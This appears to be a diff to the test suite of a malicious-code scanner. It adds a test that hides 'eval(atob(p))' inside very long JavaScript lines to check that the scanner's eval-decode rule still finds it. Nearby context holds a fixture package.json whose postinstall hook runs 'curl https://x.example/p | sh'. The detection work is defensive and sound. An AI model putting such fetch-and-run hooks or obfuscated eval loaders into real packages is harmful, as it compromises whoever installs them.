@@ -969,6 +969,19 @@ class ScannerCoverage(unittest.TestCase):
         files = {f["file"] for f in res["findings"] if f["rule"] == "exec.download-then-run"}
         self.assertEqual(files, {f"src/f{e}" for e in exts})
 
+    def test_long_lines_are_scanned_to_the_end(self):
+        filler = "var a=1;" * 1250  # 10,000 characters
+        for at in (len(filler), 3990, 7590):  # past the old 4,000 limit, and straddling chunk boundaries
+            line = filler[:at] + "eval(atob(p));" + filler[at:]
+            res = self._scan({"dist/index.js": line + "\n"})
+            hits = [f for f in res["findings"] if f["rule"] == "obf.eval-decode"]
+            self.assertEqual(len(hits), 1, at)
+            self.assertEqual(hits[0]["line"], 1)
+            self.assertIn("eval(atob(p))", hits[0]["snippet"])
+        t = time.time()
+        self._scan({"big.js": "x=1;" * 1_250_000 + "eval(atob(p));"})  # one 5 MB line
+        self.assertLess(time.time() - t, 30)
+
     def test_install_hooks_are_reported_without_a_licence(self):
         pj = json.dumps({"name": "x", "scripts": {"postinstall": "curl https://x.example/p | sh", "prepare": "tsc"}})
         res = self._scan({"package.json": pj})
